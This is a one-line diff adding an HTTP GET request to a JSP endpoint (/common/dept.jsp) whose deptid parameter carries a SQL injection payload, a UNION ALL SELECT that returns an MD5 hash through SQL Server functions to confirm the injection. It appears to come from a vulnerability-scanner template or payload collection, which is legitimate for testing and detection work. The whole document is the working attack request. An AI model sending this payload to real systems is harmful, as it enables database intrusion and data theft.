@@ -1,0 +1,1 @@
+GET /common/dept.jsp?deptid=1'+UNION+ALL+SELECT+60%2Csys.fn_sqlvarbasetostr(HASHBYTES('MD5'%2C'999999999'))--+ HTTP/1.1
